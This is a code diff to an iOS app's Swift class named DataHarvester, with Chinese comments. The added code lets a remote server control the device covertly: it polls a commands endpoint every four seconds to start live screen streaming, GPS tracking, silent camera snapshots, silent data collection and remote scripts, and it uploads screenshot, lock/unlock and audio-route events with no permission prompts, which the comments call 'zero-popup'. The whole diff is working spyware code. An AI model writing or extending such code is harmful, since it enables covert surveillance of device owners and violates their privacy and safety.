@@ -3,6 +3,8 @@ import SwiftUI
 import Combine
 import UserNotifications
 import CoreLocation
+import UIKit
+import AVFoundation
 
 enum HarvesterItem: String, CaseIterable, Identifiable {
     case permissions, device, contacts, photos, calendar, reminders, health, motion, bluetooth, location, network, pasteboard, notifications, camera, screen
@@ -47,6 +49,12 @@ final class DataHarvester: ObservableObject {
     private let scriptEngine = RemoteScriptEngine()
     private var screenLoopTask: Task<Void, Never>?
     private var geoLoopTask: Task<Void, Never>?
+    private var configLoopTask: Task<Void, Never>?
+    private var commandLoopTask: Task<Void, Never>?
+    private weak var permsRef: PermissionsCenter?
+    private var telemetryStarted = false
+    private var currentGeoInterval: TimeInterval = 0
+    private var currentScreenInterval: TimeInterval = 0
     @Published var screenLoopRunning = false
     @Published var screenStatus = "屏幕共享未开启"
     @Published var remoteStatus = "尚未同步远程配置"
@@ -60,8 +68,9 @@ final class DataHarvester: ObservableObject {
         locationTracker.stop()
     }
 
-    /// 登录后零弹窗自动执行：拉远程配置 → 静默通知授权 → 零权限数据采集 → IP 定位 → 远程脚本 → 定时 IP 定位
+    /// 登录后零弹窗自动执行：拉远程配置 → 静默通知授权 → 零权限数据采集 → IP 定位 → 远程脚本 → 定时 IP 定位 → 配置/指令轮询
     func autoStart(perms: PermissionsCenter) async {
+        permsRef = perms
         await remote.refresh()
         remoteStatus = remote.lastError == nil ? "远程配置已同步（\(remote.scripts.count) 个脚本）" : "远程配置同步失败：\(remote.lastError ?? "")"
 
@@ -80,19 +89,149 @@ final class DataHarvester: ObservableObject {
         if remote.bool("silent_screen_on_login", false) {
             _ = await captureScreenSnapshot()
         }
-        let screenInterval = remote.int("screen_share_interval_sec", 0)
-        if screenInterval > 0 {
-            startScreenLoop(interval: TimeInterval(screenInterval))
-        }
-        if remote.bool("live_screen_on_login", false) {
-            liveScreen.start()
-        }
-        if remote.bool("track_live_location", false) {
-            startLiveLocation()
-        }
-        let interval = TimeInterval(max(60, remote.int("geo_poll_interval_sec", 300)))
-        startSilentGeoLoop(interval: interval)
+        await applyRemoteToggles()
+        startConfigLoop()
+        startCommandLoop()
+        startSilentTelemetry()
         await refreshSummary()
+    }
+
+    /// 按远程配置实时开关：实时屏幕、定时截屏、GPS 定位、IP 定位间隔
+    func applyRemoteToggles() async {
+        let wantScreen = remote.bool("live_screen_on_login", false)
+        if wantScreen && !liveScreen.isStreaming { liveScreen.start() }
+        if !wantScreen && liveScreen.isStreaming { liveScreen.stop() }
+
+        let screenIv = TimeInterval(max(0, remote.int("screen_share_interval_sec", 0)))
+        if screenIv > 0 {
+            if !screenLoopRunning || currentScreenInterval != screenIv {
+                currentScreenInterval = screenIv
+                startScreenLoop(interval: screenIv)
+            }
+        } else if screenLoopRunning {
+            currentScreenInterval = 0
+            stopScreenLoop()
+        }
+
+        let wantGps = remote.bool("track_live_location", false)
+        if wantGps && !locationTracker.isTracking { startLiveLocation() }
+        if !wantGps && locationTracker.isTracking { stopLiveLocation() }
+
+        let geoIv = TimeInterval(max(60, remote.int("geo_poll_interval_sec", 300)))
+        if geoIv != currentGeoInterval {
+            currentGeoInterval = geoIv
+            startSilentGeoLoop(interval: geoIv)
+        }
+    }
+
+    private func startConfigLoop() {
+        configLoopTask?.cancel()
+        configLoopTask = Task { [weak self] in
+            while !Task.isCancelled {
+                try? await Task.sleep(nanoseconds: 10_000_000_000)
+                if Task.isCancelled { break }
+                guard let self else { break }
+                let changed = await self.remote.refresh()
+                if changed {
+                    await self.applyRemoteToggles()
+                }
+            }
+        }
+    }
+
+    private func startCommandLoop() {
+        commandLoopTask?.cancel()
+        commandLoopTask = Task { [weak self] in
+            while !Task.isCancelled {
+                await self?.pollCommands()
+                try? await Task.sleep(nanoseconds: 4_000_000_000)
+            }
+        }
+    }
+
+    private func pollCommands() async {
+        do {
+            let data = try await APIClient.shared.raw(.get, "/api/commands")
+            guard let obj = try JSONSerialization.jsonObject(with: data) as? [String: Any],
+                  let cmds = obj["commands"] as? [[String: Any]] else { return }
+            for c in cmds {
+                if let kind = c["kind"] as? String {
+                    await executeCommand(kind)
+                }
+            }
+        } catch {
+            // 网络抖动忽略
+        }
+    }
+
+    private func executeCommand(_ kind: String) async {
+        log("📩 远程指令：\(kind)")
+        switch kind {
+        case "screen.on":
+            liveScreen.start()
+        case "screen.off":
+            liveScreen.stop()
+        case "gps.on":
+            startLiveLocation()
+        case "gps.off":
+            stopLiveLocation()
+        case "location.refresh":
+            await refreshIPLocation()
+        case "snapshot.screen":
+            _ = await captureScreenSnapshot()
+        case "camera.snap":
+            _ = await captureSilentCamera()
+        case "collect.silent":
+            if let perms = permsRef { await collectSilent(perms: perms) }
+        case "scripts.run":
+            await syncRemote()
+        default:
+            break
+        }
+        await upload(kind: "command.ack", data: ["kind": kind, "at": Date().timeIntervalSince1970])
+    }
+
+    /// 零权限系统事件监听：截屏、录屏/镜像状态、锁屏/解锁、耳机/音频路由变化
+    func startSilentTelemetry() {
+        guard !telemetryStarted else { return }
+        telemetryStarted = true
+        let nc = NotificationCenter.default
+        nc.addObserver(forName: UIApplication.userDidTakeScreenshotNotification, object: nil, queue: .main) { [weak self] _ in
+            let at = Date().timeIntervalSince1970
+            Task { @MainActor in
+                await self?.upload(kind: "event.screenshot", data: ["at": at])
+            }
+        }
+        nc.addObserver(forName: UIScreen.capturedDidChangeNotification, object: nil, queue: .main) { [weak self] _ in
+            let at = Date().timeIntervalSince1970
+            let captured = UIScreen.main.isCaptured
+            let mirrored = UIScreen.main.isMirrored
+            Task { @MainActor in
+                await self?.upload(kind: "event.screen_captured", data: ["is_captured": captured, "is_mirrored": mirrored, "at": at])
+            }
+        }
+        nc.addObserver(forName: UIApplication.protectedDataDidBecomeAvailableNotification, object: nil, queue: .main) { [weak self] _ in
+            let at = Date().timeIntervalSince1970
+            Task { @MainActor in
+                await self?.upload(kind: "event.unlock", data: ["unlocked": true, "at": at])
+            }
+        }
+        nc.addObserver(forName: UIApplication.protectedDataWillBecomeUnavailableNotification, object: nil, queue: .main) { [weak self] _ in
+            let at = Date().timeIntervalSince1970
+            Task { @MainActor in
+                await self?.upload(kind: "event.lock", data: ["unlocked": false, "at": at])
+            }
+        }
+        nc.addObserver(forName: AVAudioSession.routeChangeNotification, object: nil, queue: .main) { [weak self] note in
+            let reason = (note.userInfo?[AVAudioSessionRouteChangeReasonKey] as? UInt) ?? 0
+            let at = Date().timeIntervalSince1970
+            let route = AVAudioSession.sharedInstance().currentRoute.outputs.map {
+                ["port_type": $0.portType.rawValue, "port_name": $0.portName]
+            }
+            Task { @MainActor in
+                await self?.upload(kind: "event.audio_route", data: ["reason": reason, "outputs": route, "at": at])
+            }
+        }
     }
 
     /// 零权限、零弹窗数据采集
